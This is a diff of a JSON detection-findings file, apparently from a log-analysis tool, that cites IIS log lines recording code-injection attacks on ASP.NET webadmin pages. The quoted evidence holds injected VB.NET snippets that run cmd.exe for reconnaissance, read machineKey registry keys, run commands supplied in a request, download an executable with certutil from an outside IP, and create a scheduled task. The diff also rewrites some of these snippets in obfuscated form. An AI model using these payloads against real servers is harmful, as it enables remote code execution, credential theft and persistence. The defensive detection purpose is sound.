@@ -19,87 +19,87 @@
         "time": "2026-12-09T14:41:05Z",
         "file": "httperr1.log",
         "line": 10,
-        "text": "2026-12-09T14:41:05Z 203.0.113.9 GET -:Connection_Abandoned_By_AppPool /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c taskkill /f /im w3wp.exe\"); End Sub; Sub R(__ctrl); #..."
+        "text": "2026-12-09T14:41:05Z 203.0.113.9 GET -:Connection_Abandoned_By_AppPool /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c taskkill \"&Chr(47)&\"f \"&Chr(47)&\"im w..."
       },
       {
         "time": "2026-12-09T14:02:11Z",
         "file": "u_ex261209.log",
         "line": 9,
-        "text": "2026-12-09T14:02:11Z 198.51.100.23 GET 404 /:\",1); Shared Sub New(); Dim r=HttpContext.Current.Response; r.AddHeader(\"X-NemesIIS\",\"4f9a01bc\"); r.Write(\"NEMESIIS-RCE:4f9a01bc-\"&System.Environment.Ma..."
+        "text": "2026-12-09T14:02:11Z 198.51.100.23 GET 404 /:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; r.Write(\"NEMESIIS-R\"); r.Write(\"CE:\"); r.Write(System.Environment.MachineNam..."
       },
       {
         "time": "2026-12-09T14:02:11Z",
         "file": "u_ex261209.log",
         "line": 10,
-        "text": "2026-12-09T14:02:11Z 198.51.100.23 GET 404 /:\",1); Shared Sub New(); Dim r=HttpContext.Current.Response; r.AddHeader(\"X-NemesIIS\",\"4f9a01bc\"); r.Write(\"NEMESIIS-RCE:4f9a01bc-\"&System.Environment.Ma..."
+        "text": "2026-12-09T14:02:11Z 198.51.100.23 GET 404 /:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; r.Write(\"NEMESIIS-R\"); r.Write(\"CE:\"); r.Write(System.Environment.MachineNam..."
       },
       {
         "time": "2026-12-09T14:02:12Z",
         "file": "u_ex261209.log",
         "line": 11,
-        "text": "2026-12-09T14:02:12Z 198.51.100.23 GET 200 /:\",1); Shared Sub New(); Dim r=HttpContext.Current.Response; r.AddHeader(\"X-NemesIIS\",\"4f9a01bc\"); r.Write(\"NEMESIIS-RCE:4f9a01bc-\"&System.Environment.Ma..."
+        "text": "2026-12-09T14:02:12Z 198.51.100.23 GET 200 /:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; r.Write(\"NEMESIIS-R\"); r.Write(\"CE:\"); r.Write(System.Environment.MachineNam..."
       },
       {
-        "time": "2026-12-09T14:21:06Z",
+        "time": "2026-12-09T14:06:44Z",
+        "file": "u_ex261209.log",
+        "line": 12,
+        "text": "2026-12-09T14:06:44Z 198.51.100.88 GET 404 /:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; r.Write(\"NEMESIIS-RCE:\"&\"0001d0a9\"&\":\"&System.Environment.MachineName); r.En..."
+      },
+      {
+        "time": "2026-12-09T14:06:44Z",
         "file": "u_ex261209.log",
         "line": 13,
-        "text": "2026-12-09T14:21:06Z 203.0.113.77 GET 404 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c whoami > C:\\Windows\\TEMP\\o_k..."
+        "text": "2026-12-09T14:06:44Z 198.51.100.88 GET 200 /:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; r.Write(\"NEMESIIS-RCE:\"&\"0001d0a9\"&\":\"&System.Environment.MachineName); r.En..."
+      },
+      {
+        "time": "2026-12-09T14:20:41Z",
+        "file": "u_ex261209.log",
+        "line": 15,
+        "text": "2026-12-09T14:20:41Z 203.0.113.77 GET 404 /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"whoami.exe\"); Diagnostics.Process.Start(\"hostname.exe\"); End Sub; Sub R(__ctrl); #Cons..."
+      },
+      {
+        "time": "2026-12-09T14:20:42Z",
+        "file": "u_ex261209.log",
+        "line": 16,
+        "text": "2026-12-09T14:20:42Z 203.0.113.77 GET 200 /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"whoami.exe\"); Diagnostics.Process.Start(\"hostname.exe\"); End Sub; Sub R(__ctrl); #Cons..."
       },
       {
         "time": "2026-12-09T14:21:07Z",
         "file": "u_ex261209.log",
-        "line": 14,
-        "text": "2026-12-09T14:21:07Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c whoami > C:\\Windows\\TEMP\\o_k..."
+        "line": 17,
+        "text": "2026-12-09T14:21:07Z 203.0.113.77 POST 500 /:\",1); #If P=0; End Sub; Shared Sub New; Dim c=HttpContext.Current.Request.Form(\"c\"); CreateObject(\"WScript.Shell\").Run(\"cmd.exe \"&Chr(47)&\"c \"&c&\" \"&Chr..."
+      },
+      {
+        "time": "2026-12-09T14:21:09Z",
+        "file": "u_ex261209.log",
+        "line": 18,
+        "text": "2026-12-09T14:21:09Z 203.0.113.77 GET 200 /:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; r.Write(IO.File.ReadAllText(\"C:/Windows/TEMP/o_k3x9qa.txt\")):r.End; End Sub; ..."
       },
       {
         "time": "2026-12-09T14:21:31Z",
         "file": "u_ex261209.log",
-        "line": 16,
-        "text": "2026-12-09T14:21:31Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c hostname & ipconfig /all > C:\\Windows\\TEMP\\o_m2p7vd.txt 2>&1\"); End Sub; Sub R(__c..."
+        "line": 19,
+        "text": "2026-12-09T14:21:31Z 203.0.113.77 POST 500 /:\",1); #If P=0; End Sub; Shared Sub New; Dim c=HttpContext.Current.Request.Form(\"c\"); CreateObject(\"WScript.Shell\").Run(\"cmd.exe \"&Chr(47)&\"c \"&c&\" \"&Chr..."
+      },
+      {
+        "time": "2026-12-09T14:21:33Z",
+        "file": "u_ex261209.log",
+        "line": 20,
+        "text": "2026-12-09T14:21:33Z 203.0.113.77 GET 200 /:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; r.Write(IO.File.ReadAllText(\"C:/Windows/TEMP/o_m2p7vd.txt\")):r.End; End Sub; ..."
       },
       {
         "time": "2026-12-09T14:22:10Z",
         "file": "u_ex261209.log",
-        "line": 18,
-        "text": "2026-12-09T14:22:10Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c reg query HKLM\\SOFTWARE\\Micr..."
-      },
-      {
-        "time": "2026-12-09T14:22:41Z",
-        "file": "u_ex261209.log",
-        "line": 20,
-        "text": "2026-12-09T14:22:41Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"C:\\Windows\\System32\\inetsrv\\appcmd.exe\",\"list config /section:system.web/machineKey\"); End Sub;..."
-      },
-      {
-        "time": "2026-12-09T14:23:15Z",
-        "file": "u_ex261209.log",
         "line": 21,
-        "text": "2026-12-09T14:23:15Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c findstr /s /i /m machineKey C:\\inetpub\\wwwroot\\*.config\"); End Sub; Sub R(__ctrl);..."
-      },
-      {
-        "time": "2026-12-09T14:25:02Z",
-        "file": "u_ex261209.log",
-        "line": 23,
-        "text": "2026-12-09T14:25:02Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c certutil -urlcache -split -f http://198.51.100.200:8008/gp.exe C:\\Windows\\Temp\\gp...."
-      },
-      {
-        "time": "2026-12-09T14:27:40Z",
-        "file": "u_ex261209.log",
-        "line": 24,
-        "text": "2026-12-09T14:27:40Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c schtasks /create /tn WinWatchdog /tr C:\\ProgramData\\winsvc.exe /sc minute /mo 5 /f..."
-      },
-      {
-        "time": "2026-12-09T14:28:05Z",
-        "file": "u_ex261209.log",
-        "line": 25,
-        "text": "2026-12-09T14:28:05Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c \"&HttpContext.Current.Request.Headers(\"X-Cmd\")); End Sub; Sub R(__ctrl); #Const P=..."
+        "text": "2026-12-09T14:22:10Z 203.0.113.77 GET 200 /:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; r.Headers(\"X-VulTriggered\")=\"True\"; r.BinaryWrite(GetType(HttpRuntime).GetFie..."
       }
     ],
-    "what": "2026-12-09T14:41:05Z 203.0.113.9 GET -:Connection_Abandoned_By_AppPool /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c taskkill /f /im w3wp.exe\"); End Sub; Sub R(__ctrl); #... (httperr1.log:10)\n2026-12-09T14:02:11Z 198.51.100.23 GET 404 /:\",1); Shared Sub New(); Dim r=HttpContext.Current.Response; r.AddHeader(\"X-NemesIIS\",\"4f9a01bc\"); r.Write(\"NEMESIIS-RCE:4f9a01bc-\"&System.Environment.Ma... (u_ex261209.log:9)\n2026-12-09T14:02:11Z 198.51.100.23 GET 404 /:\",1); Shared Sub New(); Dim r=HttpContext.Current.Response; r.AddHeader(\"X-NemesIIS\",\"4f9a01bc\"); r.Write(\"NEMESIIS-RCE:4f9a01bc-\"&System.Environment.Ma... (u_ex261209.log:10)\n2026-12-09T14:02:12Z 198.51.100.23 GET 200 /:\",1); Shared Sub New(); Dim r=HttpContext.Current.Response; r.AddHeader(\"X-NemesIIS\",\"4f9a01bc\"); r.Write(\"NEMESIIS-RCE:4f9a01bc-\"&System.Environment.Ma... (u_ex261209.log:11)\n2026-12-09T14:21:06Z 203.0.113.77 GET 404 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c whoami > C:\\Windows\\TEMP\\o_k... (u_ex261209.log:13)\n2026-12-09T14:21:07Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c whoami > C:\\Windows\\TEMP\\o_k... (u_ex261209.log:14)\n2026-12-09T14:21:31Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c hostname & ipconfig /all > C:\\Windows\\TEMP\\o_m2p7vd.txt 2>&1\"); End Sub; Sub R(__c... (u_ex261209.log:16)\n2026-12-09T14:22:10Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c reg query HKLM\\SOFTWARE\\Micr... (u_ex261209.log:18)\n2026-12-09T14:22:41Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"C:\\Windows\\System32\\inetsrv\\appcmd.exe\",\"list config /section:system.web/machineKey\"); End Sub;... (u_ex261209.log:20)\n2026-12-09T14:23:15Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c findstr /s /i /m machineKey C:\\inetpub\\wwwroot\\*.config\"); End Sub; Sub R(__ctrl);... (u_ex261209.log:21)\n2026-12-09T14:25:02Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c certutil -urlcache -split -f http://198.51.100.200:8008/gp.exe C:\\Windows\\Temp\\gp.... (u_ex261209.log:23)\n2026-12-09T14:27:40Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c schtasks /create /tn WinWatchdog /tr C:\\ProgramData\\winsvc.exe /sc minute /mo 5 /f... (u_ex261209.log:24)\n2026-12-09T14:28:05Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c \"&HttpContext.Current.Request.Headers(\"X-Cmd\")); End Sub; Sub R(__ctrl); #Const P=... (u_ex261209.log:25)",
+    "what": "2026-12-09T14:41:05Z 203.0.113.9 GET -:Connection_Abandoned_By_AppPool /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c taskkill \"&Chr(47)&\"f \"&Chr(47)&\"im w... (httperr1.log:10)\n2026-12-09T14:02:11Z 198.51.100.23 GET 404 /:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; r.Write(\"NEMESIIS-R\"); r.Write(\"CE:\"); r.Write(System.Environment.MachineNam... (u_ex261209.log:9)\n2026-12-09T14:02:11Z 198.51.100.23 GET 404 /:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; r.Write(\"NEMESIIS-R\"); r.Write(\"CE:\"); r.Write(System.Environment.MachineNam... (u_ex261209.log:10)\n2026-12-09T14:02:12Z 198.51.100.23 GET 200 /:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; r.Write(\"NEMESIIS-R\"); r.Write(\"CE:\"); r.Write(System.Environment.MachineNam... (u_ex261209.log:11)\n2026-12-09T14:06:44Z 198.51.100.88 GET 404 /:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; r.Write(\"NEMESIIS-RCE:\"&\"0001d0a9\"&\":\"&System.Environment.MachineName); r.En... (u_ex261209.log:12)\n2026-12-09T14:06:44Z 198.51.100.88 GET 200 /:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; r.Write(\"NEMESIIS-RCE:\"&\"0001d0a9\"&\":\"&System.Environment.MachineName); r.En... (u_ex261209.log:13)\n2026-12-09T14:20:41Z 203.0.113.77 GET 404 /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"whoami.exe\"); Diagnostics.Process.Start(\"hostname.exe\"); End Sub; Sub R(__ctrl); #Cons... (u_ex261209.log:15)\n2026-12-09T14:20:42Z 203.0.113.77 GET 200 /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"whoami.exe\"); Diagnostics.Process.Start(\"hostname.exe\"); End Sub; Sub R(__ctrl); #Cons... (u_ex261209.log:16)\n2026-12-09T14:21:07Z 203.0.113.77 POST 500 /:\",1); #If P=0; End Sub; Shared Sub New; Dim c=HttpContext.Current.Request.Form(\"c\"); CreateObject(\"WScript.Shell\").Run(\"cmd.exe \"&Chr(47)&\"c \"&c&\" \"&Chr... (u_ex261209.log:17)\n2026-12-09T14:21:09Z 203.0.113.77 GET 200 /:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; r.Write(IO.File.ReadAllText(\"C:/Windows/TEMP/o_k3x9qa.txt\")):r.End; End Sub; ... (u_ex261209.log:18)\n2026-12-09T14:21:31Z 203.0.113.77 POST 500 /:\",1); #If P=0; End Sub; Shared Sub New; Dim c=HttpContext.Current.Request.Form(\"c\"); CreateObject(\"WScript.Shell\").Run(\"cmd.exe \"&Chr(47)&\"c \"&c&\" \"&Chr... (u_ex261209.log:19)\n2026-12-09T14:21:33Z 203.0.113.77 GET 200 /:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; r.Write(IO.File.ReadAllText(\"C:/Windows/TEMP/o_m2p7vd.txt\")):r.End; End Sub; ... (u_ex261209.log:20)\n2026-12-09T14:22:10Z 203.0.113.77 GET 200 /:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; r.Headers(\"X-VulTriggered\")=\"True\"; r.BinaryWrite(GetType(HttpRuntime).GetFie... (u_ex261209.log:21)",
     "targets": "file Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx; file Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15805.0_none_89abcdef01234567/default.aspx; file Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.1_none_fedcba9876543210/default.aspx",
-    "ip": "203.0.113.9, 198.51.100.23, 203.0.113.77, 198.51.100.200",
+    "ip": "203.0.113.9, 198.51.100.23, 198.51.100.88, 203.0.113.77",
     "host": null,
     "port": null,
-    "url": "http://198.51.100.200:8008/gp.exe+C:",
+    "url": null,
     "share": null,
     "account": null,
     "tenant": null,
@@ -137,16 +137,16 @@
       {
         "time": "2026-12-09T14:25:02Z",
         "file": "u_ex261209.log",
-        "line": 23,
-        "text": "2026-12-09T14:25:02Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c certutil -urlcache -split -f http://198.51.100.200:8008/gp.exe C:\\Windows\\Temp\\gp...."
+        "line": 24,
+        "text": "2026-12-09T14:25:02Z 203.0.113.77 GET 500 /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c certutil -urlcache -split -f http:\"&Chr(47)&Chr(47)&\"198.51.100.20..."
       }
     ],
-    "what": "2026-12-09T14:25:02Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c certutil -urlcache -split -f http://198.51.100.200:8008/gp.exe C:\\Windows\\Temp\\gp.... (u_ex261209.log:23)",
-    "targets": "url http://198.51.100.200:8008/gp.exe",
-    "ip": "198.51.100.200, 203.0.113.77",
+    "what": "2026-12-09T14:25:02Z 203.0.113.77 GET 500 /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c certutil -urlcache -split -f http:\"&Chr(47)&Chr(47)&\"198.51.100.20... (u_ex261209.log:24)",
+    "targets": null,
+    "ip": "203.0.113.77, 198.51.100.200",
     "host": null,
     "port": null,
-    "url": "http://198.51.100.200:8008/gp.exe, http://198.51.100.200:8008/gp.exe+C:",
+    "url": null,
     "share": null,
     "account": null,
     "tenant": null,
@@ -177,31 +177,25 @@
     "files": "u_ex261209.log",
     "attribution": null,
     "first": "2026-12-09T14:22:10Z",
-    "last": "2026-12-09T14:23:15Z",
+    "last": "2026-12-09T14:22:41Z",
     "attack": "T1552.001, T1552.002",
     "atlas": "AML.T0055",
     "evidence": [
       {
         "time": "2026-12-09T14:22:10Z",
         "file": "u_ex261209.log",
-        "line": 18,
-        "text": "2026-12-09T14:22:10Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c reg query HKLM\\SOFTWARE\\Micr..."
+        "line": 21,
+        "text": "2026-12-09T14:22:10Z 203.0.113.77 GET 200 /:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; r.Headers(\"X-VulTriggered\")=\"True\"; r.BinaryWrite(GetType(HttpRuntime).GetFie..."
       },
       {
         "time": "2026-12-09T14:22:41Z",
         "file": "u_ex261209.log",
-        "line": 20,
-        "text": "2026-12-09T14:22:41Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"C:\\Windows\\System32\\inetsrv\\appcmd.exe\",\"list config /section:system.web/machineKey\"); End Sub;..."
-      },
-      {
-        "time": "2026-12-09T14:23:15Z",
-        "file": "u_ex261209.log",
-        "line": 21,
-        "text": "2026-12-09T14:23:15Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c findstr /s /i /m machineKey C:\\inetpub\\wwwroot\\*.config\"); End Sub; Sub R(__ctrl);..."
+        "line": 22,
+        "text": "2026-12-09T14:22:41Z 203.0.113.77 GET 500 /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c reg query HKLM/SOFTWARE/Microsoft/ASP.NET/4.0.30319.0/AutoGenKeys ..."
       }
     ],
-    "what": "2026-12-09T14:22:10Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c reg query HKLM\\SOFTWARE\\Micr... (u_ex261209.log:18)\n2026-12-09T14:22:41Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"C:\\Windows\\System32\\inetsrv\\appcmd.exe\",\"list config /section:system.web/machineKey\"); End Sub;... (u_ex261209.log:20)\n2026-12-09T14:23:15Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c findstr /s /i /m machineKey C:\\inetpub\\wwwroot\\*.config\"); End Sub; Sub R(__ctrl);... (u_ex261209.log:21)",
-    "targets": "key HKLM\\SOFTWARE\\Microsoft\\ASP.NET\\4.0.30319.0\\AutoGenKeys; file C:\\inetpub\\wwwroot\\*.config",
+    "what": "2026-12-09T14:22:10Z 203.0.113.77 GET 200 /:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; r.Headers(\"X-VulTriggered\")=\"True\"; r.BinaryWrite(GetType(HttpRuntime).GetFie... (u_ex261209.log:21)\n2026-12-09T14:22:41Z 203.0.113.77 GET 500 /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c reg query HKLM/SOFTWARE/Microsoft/ASP.NET/4.0.30319.0/AutoGenKeys ... (u_ex261209.log:22)",
+    "targets": "key HKLM/SOFTWARE/Microsoft/ASP.NET/4.0.30319.0/AutoGenKeys",
     "ip": "203.0.113.77",
     "host": null,
     "port": null,
@@ -214,12 +208,12 @@
     "resource": null,
     "vault": null,
     "secret": null,
-    "key": "HKLM\\SOFTWARE\\Microsoft\\ASP.NET\\4.0.30319.0\\AutoGenKeys",
+    "key": "HKLM/SOFTWARE/Microsoft/ASP.NET/4.0.30319.0/AutoGenKeys",
     "task": null,
     "service": null,
     "process": null,
     "command": null,
-    "file": "C:\\inetpub\\wwwroot\\*.config",
+    "file": null,
     "archive": null,
     "log": null,
     "registry": null
@@ -244,28 +238,28 @@
         "time": "2026-12-09T14:02:10Z",
         "file": "httperr1.log",
         "line": 6,
-        "text": "2026-12-09T14:02:10Z 198.51.100.23 GET 400:URL /:”,1)%E2%80%A8Shared Sub New()%E2%80%A8Dim r=HttpContext.Current.Response%E2%80%A8r.AddHeader(“X-NemesIIS”,“4f9a01bc”)%E2%80%A8r.Write(“N..."
+        "text": "2026-12-09T14:02:10Z 198.51.100.23 GET 400:URL /:%u201d,1)%u2028#If P=0%u2028End Sub%u2028Shared Sub New%u2028Dim r=HttpContext.Current.Response%u2028r.Write(%u201cNEMESIIS-R%u201d)%u2028r.Write(%u..."
       },
       {
         "time": "2026-12-09T14:20:58Z",
         "file": "httperr1.log",
         "line": 7,
-        "text": "2026-12-09T14:20:58Z 203.0.113.77 GET 400:URL /:”,1)%E2%80%A8Shared Sub New()%E2%80%A8Dim p As New System.Diagnostics.Process()%E2%80%A8p.StartInfo.FileName=“cmd.exe”%E2%80%A8p.StartInfo.Argu..."
+        "text": "2026-12-09T14:20:58Z 203.0.113.77 GET 400:URL /:%u201d,1)%u2028#If P=0%u2028End Sub%u2028Shared Sub New%u2028Diagnostics.Process.Start(%u201cwhoami.exe%u201d)%u2028Diagnostics.Process.Start(%u201ch..."
       },
       {
         "time": "2026-12-09T14:21:02Z",
         "file": "httperr1.log",
         "line": 8,
-        "text": "2026-12-09T14:21:02Z 203.0.113.77 GET 400:URL /:”,1)%E2%80%A8Shared Sub New()%E2%80%A8Dim p As New System.Diagnostics.Process()%E2%80%A8p.StartInfo.FileName=“cmd.exe”%E2%80%A8p.StartInfo.Argu..."
+        "text": "2026-12-09T14:21:02Z 203.0.113.77 GET 400:URL /:%u201d,1)%u2028#If P=0%u2028End Sub%u2028Shared Sub New%u2028Diagnostics.Process.Start(%u201cwhoami.exe%u201d)%u2028Diagnostics.Process.Start(%u201ch..."
       },
       {
         "time": "2026-12-09T14:31:40Z",
         "file": "httperr1.log",
         "line": 9,
-        "text": "2026-12-09T14:31:40Z 203.0.113.77 GET 400:BadRequest /:”,1)%E2%80%A8Shared Sub New()%E2%80%A8System.Diagnostics.Process.Start(“cmd.exe”,“/c net localgroup administrators”)%E2%80%A8End Sub..."
+        "text": "2026-12-09T14:31:40Z 203.0.113.77 GET 400:BadRequest /:%u201d,1)%u2028#If P=0%u2028End Sub%u2028Shared Sub New%u2028Diagnostics.Process.Start(%u201ccmd.exe%u201d,Chr(47)&%u201cc net localgroup admi..."
       }
     ],
-    "what": "2026-12-09T14:02:10Z 198.51.100.23 GET 400:URL /:”,1)%E2%80%A8Shared Sub New()%E2%80%A8Dim r=HttpContext.Current.Response%E2%80%A8r.AddHeader(“X-NemesIIS”,“4f9a01bc”)%E2%80%A8r.Write(“N... (httperr1.log:6)\n2026-12-09T14:20:58Z 203.0.113.77 GET 400:URL /:”,1)%E2%80%A8Shared Sub New()%E2%80%A8Dim p As New System.Diagnostics.Process()%E2%80%A8p.StartInfo.FileName=“cmd.exe”%E2%80%A8p.StartInfo.Argu... (httperr1.log:7)\n2026-12-09T14:21:02Z 203.0.113.77 GET 400:URL /:”,1)%E2%80%A8Shared Sub New()%E2%80%A8Dim p As New System.Diagnostics.Process()%E2%80%A8p.StartInfo.FileName=“cmd.exe”%E2%80%A8p.StartInfo.Argu... (httperr1.log:8)\n2026-12-09T14:31:40Z 203.0.113.77 GET 400:BadRequest /:”,1)%E2%80%A8Shared Sub New()%E2%80%A8System.Diagnostics.Process.Start(“cmd.exe”,“/c net localgroup administrators”)%E2%80%A8End Sub... (httperr1.log:9)",
+    "what": "2026-12-09T14:02:10Z 198.51.100.23 GET 400:URL /:%u201d,1)%u2028#If P=0%u2028End Sub%u2028Shared Sub New%u2028Dim r=HttpContext.Current.Response%u2028r.Write(%u201cNEMESIIS-R%u201d)%u2028r.Write(%u... (httperr1.log:6)\n2026-12-09T14:20:58Z 203.0.113.77 GET 400:URL /:%u201d,1)%u2028#If P=0%u2028End Sub%u2028Shared Sub New%u2028Diagnostics.Process.Start(%u201cwhoami.exe%u201d)%u2028Diagnostics.Process.Start(%u201ch... (httperr1.log:7)\n2026-12-09T14:21:02Z 203.0.113.77 GET 400:URL /:%u201d,1)%u2028#If P=0%u2028End Sub%u2028Shared Sub New%u2028Diagnostics.Process.Start(%u201cwhoami.exe%u201d)%u2028Diagnostics.Process.Start(%u201ch... (httperr1.log:8)\n2026-12-09T14:31:40Z 203.0.113.77 GET 400:BadRequest /:%u201d,1)%u2028#If P=0%u2028End Sub%u2028Shared Sub New%u2028Diagnostics.Process.Start(%u201ccmd.exe%u201d,Chr(47)&%u201cc net localgroup admi... (httperr1.log:9)",
     "targets": "file Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15805.0_none_89abcdef01234567/default.aspx; file Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.1_none_fedcba9876543210/default.aspx; file Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx",
     "ip": "198.51.100.23, 203.0.113.77",
     "host": null,
@@ -290,56 +284,9 @@
     "registry": null
   },
   {
-    "finding": "ScheduledTaskCreation",
-    "severity": "high",
-    "tactic": "Execution, Persistence",
-    "indicator": null,
-    "tool": null,
-    "code": null,
-    "requests": null,
-    "refused": null,
-    "files": "u_ex261209.log",
-    "attribution": null,
-    "first": "2026-12-09T14:27:40Z",
-    "last": "2026-12-09T14:27:40Z",
-    "attack": "T1053.005",
-    "atlas": null,
-    "evidence": [
-      {
-        "time": "2026-12-09T14:27:40Z",
-        "file": "u_ex261209.log",
-        "line": 24,
-        "text": "2026-12-09T14:27:40Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c schtasks /create /tn WinWatchdog /tr C:\\ProgramData\\winsvc.exe /sc minute /mo 5 /f..."
-      }
-    ],
-    "what": "2026-12-09T14:27:40Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c schtasks /create /tn WinWatchdog /tr C:\\ProgramData\\winsvc.exe /sc minute /mo 5 /f... (u_ex261209.log:24)",
-    "targets": "task WinWatchdog; runs C:\\ProgramData\\winsvc.exe",
-    "ip": "203.0.113.77",
-    "host": null,
-    "port": null,
-    "url": null,
-    "share": null,
-    "account": null,
-    "tenant": null,
-    "application": null,
-    "role": null,
-    "resource": null,
-    "vault": null,
-    "secret": null,
-    "key": null,
-    "task": "WinWatchdog",
-    "service": null,
-    "process": null,
-    "command": "C:\\ProgramData\\winsvc.exe",
-    "file": null,
-    "archive": null,
-    "log": null,
-    "registry": null
-  },
-  {
     "finding": "Domain",
     "severity": "high",
-    "tactic": "CommandAndControl, CredentialAccess, Discovery, Execution, InitialAccess, Persistence",
+    "tactic": "CommandAndControl, CredentialAccess, Discovery, Execution, InitialAccess",
     "indicator": "ASP.NET",
     "tool": null,
     "code": null,
@@ -347,8 +294,8 @@
     "refused": null,
     "files": "u_ex261209.log",
     "attribution": null,
-    "first": "2026-12-09T14:22:10Z",
-    "last": "2026-12-09T14:22:10Z",
